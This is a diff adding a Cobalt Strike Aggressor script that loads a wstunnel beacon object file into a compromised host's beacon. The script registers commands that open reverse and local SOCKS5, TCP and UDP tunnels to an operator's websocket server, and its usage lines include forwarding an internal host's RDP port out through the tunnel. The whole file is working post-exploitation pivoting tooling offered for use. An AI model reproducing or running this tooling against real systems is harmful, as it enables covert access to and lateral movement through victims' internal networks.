@@ -1,0 +1,95 @@
+# wstunnel.cna -- wstunnel client for beacon (loads wstunnel.x64.o, x64 only)
+#
+#   wstunnel ws[s]://SERVER:PORT -R socks5://0.0.0.0:1080 [options]
+#   wstunnel ws[s]://SERVER:PORT -L socks5://127.0.0.1:1080 [options]
+#   wstunnel ws[s]://SERVER:PORT -R tcp://0.0.0.0:3390:10.0.0.5:3389
+#   wstunnel-status [log]       tunnels, counters, the tail (or all) of the engine's log
+#   wstunnel-stop               stop the engine: every socket to the server is closed
+#   wstunnel-selftest           known-answer checks of the crypto, parsers and token format
+#   wstunnel-help               the full syntax
+#
+# The engine keeps running after the command returns. It lives in a private copy of
+# the object file on a threadpool thread, and its handle is kept in beacon's value
+# store (BeaconAddValue). That store exists from Cobalt Strike 4.9 on; on an older
+# beacon the object does not load. One engine per beacon: a second wstunnel command
+# stops the first one and starts in its place.
+#
+# The object file is read from next to this script (wstunnel.x64.o); the build puts a
+# copy of dist/wstunnel.x64.o there, so this folder is all that needs handing out.
+# Load this script once per client: the commands register themselves for every beacon.
+
+sub wt_text {
+	# $1 = the command line as typed, $2 = how many characters the command name takes
+	# up. Everything after it, without the blanks in between.
+	local('$t');
+	if (strlen($1) <= $2) {
+		return "";
+	}
+	$t = substr($1, $2);
+	while (strlen($t) > 0 && substr($t, 0, 1) eq " ") {
+		$t = substr($t, 1);
+	}
+	return $t;
+}
+
+sub wt_send {
+	# $1 beacon id, $2 command (1 run, 2 stop, 3 status, 4 selftest, 5 help),
+	# $3 the text after the command name, $4 the command line as typed (for the task log)
+	local('$handle $data $args');
+	if (!-is64 $1) {
+		berror($1, "wstunnel: the object file is x64 only");
+		return;
+	}
+	$handle = openf(script_resource("wstunnel.x64.o"));
+	$data   = readb($handle, -1);
+	closef($handle);
+	# "i" is a 4-byte integer and "z" a zero-terminated string; "Z" would be wide chars
+	$args   = bof_pack($1, "iz", $2, $3);
+	btask($1, "Tasked beacon to run: $+ $4", "T1572");
+	beacon_inline_execute($1, $data, "go", $args);
+}
+
+alias wstunnel {
+	wt_send($1, 1, wt_text($0, 9), $0);
+}
+
+alias wstunnel-status {
+	wt_send($1, 3, wt_text($0, 16), $0);
+}
+
+alias wstunnel-stop {
+	wt_send($1, 2, "", $0);
+}
+
+alias wstunnel-selftest {
+	wt_send($1, 4, "", $0);
+}
+
+alias wstunnel-help {
+	wt_send($1, 5, "", $0);
+}
+
+beacon_command_register(
+	"wstunnel",
+	"wstunnel SERVER {-L | -R} SPEC ... [options]",
+	"Run a wstunnel client in the beacon's process: reverse and local SOCKS5, TCP, UDP and HTTP-proxy tunnels over a websocket to a wstunnel server. It keeps running in the background; wstunnel-status shows it, wstunnel-stop ends it. wstunnel-help prints the syntax.");
+
+beacon_command_register(
+	"wstunnel-status",
+	"wstunnel-status [log]",
+	"Show the wstunnel engine: state, each tunnel with its visitor and session counters, the last error, and the last eight log lines (all of them with: wstunnel-status log).");
+
+beacon_command_register(
+	"wstunnel-stop",
+	"wstunnel-stop",
+	"Stop the wstunnel engine and close everything it opened, then report its totals.");
+
+beacon_command_register(
+	"wstunnel-selftest",
+	"wstunnel-selftest",
+	"Run the object file's built-in checks (hashes, HMAC, the tunnel token, the SOCKS5 and HTTP parsers) without touching the network.");
+
+beacon_command_register(
+	"wstunnel-help",
+	"wstunnel-help",
+	"Print the wstunnel BOF's command line syntax.");
